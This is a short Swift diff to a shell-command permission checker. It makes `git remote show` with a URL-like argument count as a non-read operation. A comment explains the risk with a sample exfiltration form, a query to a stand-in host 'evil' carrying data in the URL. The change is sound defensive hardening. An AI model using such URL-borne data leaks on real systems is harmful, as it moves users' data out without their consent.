@@ -209,7 +209,12 @@ class ShellExecutor {
             let flags = modes.union(["--sort", "--format", "--color", "--no-color", "--column", "--no-column"])
             return !isListing(flags: flags, listModes: modes)
         case "remote":
-            return !(rest.isEmpty || rest == ["-v"] || rest == ["--verbose"] || rest.first == "get-url" || rest.first == "show")
+            // `git remote show <url>` queries that URL over the network, so the URL itself can
+            // carry data out (`show https://evil/?d=...`): only a configured remote NAME is a read.
+            if rest.first == "show" {
+                return rest.dropFirst().contains { $0.contains(":") || $0.contains("/") || $0.contains("@") }
+            }
+            return !(rest.isEmpty || rest == ["-v"] || rest == ["--verbose"] || rest.first == "get-url")
         default:
             return false
         }
